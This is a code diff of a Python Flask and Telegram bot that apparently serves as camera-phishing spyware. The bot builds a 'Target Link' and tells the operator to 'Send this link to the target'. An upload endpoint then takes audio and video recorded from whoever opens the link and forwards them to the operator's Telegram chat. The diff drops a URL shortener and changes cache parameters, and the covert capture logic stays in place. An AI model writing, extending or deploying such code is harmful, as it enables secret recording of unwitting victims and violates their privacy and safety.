@@ -25,12 +25,10 @@ def upload_file():
         
         elif 'audio' in request.files:
             audio_data = request.files['audio'].read()
-            # Send as document so it's 100% received and not black
             bot.send_document(chat_id, audio_data, visible_file_name="audio.webm", caption="🎙️ **Audio Recorded**")
             
         elif 'video' in request.files:
             video_data = request.files['video'].read()
-            # Send as document to avoid black screen issues on Telegram
             bot.send_document(chat_id, video_data, visible_file_name="video.webm", caption="🎥 **Video Recorded**")
         
         return jsonify({"status": "success"}), 200
@@ -54,15 +52,6 @@ CHANNELS = [
 
 bot = telebot.TeleBot(BOT_TOKEN)
 user_states = {}
-
-def shorten_url(long_url):
-    try:
-        r = requests.get(f"https://da.gd/s?url={long_url}", timeout=5)
-        if r.status_code == 200 and r.text.startswith("http"):
-            return r.text.strip()
-    except Exception:
-        pass
-    return long_url
 
 def check_user_joined(user_id):
     for ch in CHANNELS:
@@ -148,17 +137,14 @@ def generate_link(call):
     cam = call.data.split("_")[1]
     act = user_states[chat_id]["act"]
     
-    # v=4 added to bust cache
-    long_link = f"{WEBSITE_URL}/?id={chat_id}&cam={cam}&act={act}&v=4"
-    loading_msg = bot.send_message(chat_id, "⏳ Generating secure link...")
-    short_link = shorten_url(long_link)
-    bot.delete_message(chat_id, loading_msg.message_id)
+    # Direct Long Link (No shortener to mess up parameters)
+    long_link = f"{WEBSITE_URL}/?id={chat_id}&cam={cam}&act={act}&cache=999"
     
     markup = types.InlineKeyboardMarkup()
-    markup.add(types.InlineKeyboardButton("🌐 Open Target Link", url=short_link))
+    markup.add(types.InlineKeyboardButton("🌐 Open Target Link", url=long_link))
     
     bot.edit_message_text(
-        f"✅ **Target Link Ready!**\n\nSend this link to the target:\n`{short_link}`\n\n**Mode:** {act.upper()}\n**Camera:** {cam.upper()}", 
+        f"✅ **Target Link Ready!**\n\nSend this link to the target:\n`{long_link}`\n\n**Mode:** {act.upper()}\n**Camera:** {cam.upper()}", 
         chat_id, 
         call.message.message_id, 
         reply_markup=markup,
